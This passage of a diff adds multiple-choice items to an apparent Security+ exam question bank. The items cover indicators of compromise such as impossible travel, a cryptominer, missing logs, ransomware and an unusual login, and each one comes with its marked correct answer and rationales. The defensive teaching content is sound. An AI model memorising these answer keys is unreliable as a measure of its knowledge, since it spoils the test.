+    - { id: a, text: "1 impossible travel, 2 concurrent sessions", why: "The two descriptions are swapped here.", tempting: "Both speak about places.", when: "Right in the opposite order." }
+    - { id: b, text: "1 blocked content, 2 missing logs", why: "Nothing was blocked, and the logs exist.", tempting: "Both are indicators.", when: "Right in no case." }
+    - { id: c, text: "1 resource consumption, 2 account lockout", why: "Neither load nor a lockout is mentioned.", tempting: "Three devices use resources.", when: "Right in no case." }
+    - { id: d, text: "1 concurrent sessions, 2 impossible travel", correct: true, why: "One is about sessions at the same time, and the other about the time between two places." }
+  explanation: "Both can have harmless causes: a VPN, a phone and a laptop, a shared account. Check with the user through a known channel, and look at the device and the behavior in the session."
+  clues: ["at 14:05", "09:00", "09:25"]
+  misconception: one-indicator-proof
+  refs: [comptia-sy0-701]
+- id: q-2.4-108
+  topics: [2.4/indicators/resource-consumption]
+  lesson: 2.4-indicators#resource-consumption
+  style: troubleshooting
+  difficulty: 3
+  seconds: 80
+  scenario: "```\nsrv-web2   CPU 99% since Saturday 02:14\nprocess    \"kworkerd\" started by user www-data from /tmp/.x/\nnetwork    small, constant connection to 198.51.100.61:3333\n```"
+  stem: "What is MOST likely running here?"
+  choices:
+    - { id: a, text: "Cryptocurrency mining by an intruder", correct: true, why: "A hidden folder, the web server's account, full load and a constant small connection fit together." }
+    - { id: b, text: "A nightly backup that takes longer than planned", why: "It would run from a program folder and move a lot of data.", tempting: "Backups run on weekends.", when: "Right with large amounts of data and a known program." }
+    - { id: c, text: "A process of the operating system, because of its name", why: "The name is a disguise, and the path /tmp/.x/ gives it away.", tempting: "Real processes are called kworker.", when: "Right in no case." }
+    - { id: d, text: "A denial-of-service attack from the internet", why: "The traffic is small and constant.", tempting: "The server is overloaded.", when: "Right with a flood of requests." }
+  explanation: "The miner is annoying, and the way in is worse: somebody could run programs on the web server. Close the gap, rebuild the server, and look for what else was done with the same access."
+  clues: ["/tmp/.x/", "CPU 99%"]
+  misconception: one-indicator-proof
+  refs: [comptia-sy0-701]
+- id: q-2.4-109
+  topics: [2.4/indicators/missing-logs, 2.4/indicators/out-of-cycle-logging]
+  lesson: 2.4-indicators#missing-logs
+  style: log-interpretation
+  difficulty: 4
+  seconds: 90
+  scenario: "```\nEntries per hour, server \"hr-app\"\nFri 21:00  410     Sat 03:00     0\nSat 01:00  395     Sat 04:00     0\nSat 02:00  402     Sat 05:00   388\n```"
+  stem: "What is the BEST assumption about Saturday from 3 to 5 a.m.?"
+  choices:
+    - { id: a, text: "Nothing happened, because nothing was logged", why: "Then the server would still write its usual 400 entries.", tempting: "No entries, no events.", when: "Right for a server that was switched off as planned." }
+    - { id: b, text: "Somebody may have switched off or deleted the logs", correct: true, why: "Silence on a server that always writes is an indicator of its own." }
+    - { id: c, text: "The employees of HR were on their weekend", why: "The numbers on Friday night show that the entries do not depend on people.", tempting: "It was Saturday.", when: "Right if nights were always silent." }
+    - { id: d, text: "The log server deletes entries on Saturdays", why: "Then other servers would have the same gap.", tempting: "Logs are deleted at some point.", when: "Right if all the servers had the gap." }
+  explanation: "Compare with other servers and with the same hours of last week. Then look at sources that the attacker does not control: firewall, central log server, hypervisor. An alarm for \"no entries\" would have reported it at 3:15."
+  clues: ["0", "0", "402"]
+  misconception: no-logs-no-incident
+  refs: [comptia-sy0-701]
+- id: q-2.4-110
+  topics: [2.4/indicators/blocked-content, 2.4/indicators/published-documented]
+  lesson: 2.4-indicators#blocked-content
+  style: next-action
+  difficulty: 3
+  seconds: 80
+  stem: "An agency publishes 12 addresses that a group of attackers uses. The web filter now blocks them. What else should be done?"
+  choices:
+    - { id: a, text: "Nothing, because the addresses can no longer be reached", why: "An infection from last month is still in the network.", tempting: "The block works.", when: "Right in no case." }
+    - { id: b, text: "Test from an office computer whether the addresses still answer", why: "This warns the attackers and can cause an infection.", tempting: "Testing creates certainty.", when: "Right in no case." }
+    - { id: c, text: "Search the logs of the last months for these addresses", correct: true, why: "The block helps from today on, and the logs show whether somebody was already there." }
+    - { id: d, text: "Delete old logs, because the addresses are known now", why: "They are exactly the evidence that is needed.", tempting: "Storage is expensive.", when: "Right in no case." }
+  explanation: "Published indicators look forward and backward: block and search. A hit in old logs is a reason for an investigation. No hit is a good sign and no proof, because attackers change addresses."
+  clues: ["What else"]
+  misconception: no-logs-no-incident
+  refs: [comptia-sy0-701]
+- id: q-2.4-111
+  topics: [2.4/indicators/resource-inaccessibility]
+  lesson: 2.4-indicators#resource-inaccessibility
+  style: first-action
+  difficulty: 4
+  seconds: 90
+  stem: "Users report that files on a drive cannot be opened. Their names now end in \".nx7\". New files are affected every minute. What is done FIRST?"
+  choices:
+    - { id: a, text: "Search the internet for the ending \".nx7\"", why: "It is useful, and in the meantime files are being lost.", tempting: "The name of the malware helps later.", when: "Right as the next step, by a second person." }
+    - { id: b, text: "Restore the drive from last night's backup right now", why: "The restored files would be encrypted again.", tempting: "The files are needed.", when: "Right after the attack has been stopped." }
+    - { id: c, text: "Rename the files back to their old names", why: "The content is encrypted, and not only the name.", tempting: "The ending is the visible change.", when: "Right in no case." }
+    - { id: d, text: "Separate the server and the writing computer from the network", correct: true, why: "Every minute costs more files, so the writing has to stop." }
+  explanation: "Stop, then understand, then restore. The file server's log shows which computer and which account write the files. Isolate both, but do not switch them off: the key may still be in memory."
+  clues: ["every minute", "FIRST"]
+  misconception: delete-malware-done
+  refs: [comptia-sy0-701]
+- id: q-2.4-112
+  topics: [2.4/indicators]
+  lesson: 2.4-indicators#reading-indicators
+  style: scenario
+  difficulty: 4
+  seconds: 90
+  scenario: "Finding: one login of a user at 04:12 from her usual laptop, her usual city, with a second factor. She normally starts at 08:00."
+  stem: "How should this be judged?"
+  choices:
+    - { id: a, text: "As a weak hint: ask her briefly, and look for further signs", correct: true, why: "Only the time is unusual, and everything else fits." }
+    - { id: b, text: "As proof of an attack: dismiss her and inform the police", why: "One deviation alone is no proof.", tempting: "The time is suspicious.", when: "Right in no case." }
+    - { id: c, text: "As irrelevant: delete the entry from the log", why: "Logs are never deleted because of a judgment.", tempting: "It looks harmless.", when: "Right in no case." }
+    - { id: d, text: "As proof of a stolen laptop: lock all the accounts of the department", why: "Second factor and city speak against it, and the others are not involved.", tempting: "Laptops do get stolen.", when: "Right in no case." }
+  explanation: "One indicator raises a question, and several together give an answer. Count what fits and what does not. A friendly question to the user often clears up the case in a minute."
+  clues: ["04:12", "usual laptop"]
+  misconception: one-indicator-proof
+  refs: [comptia-sy0-701]
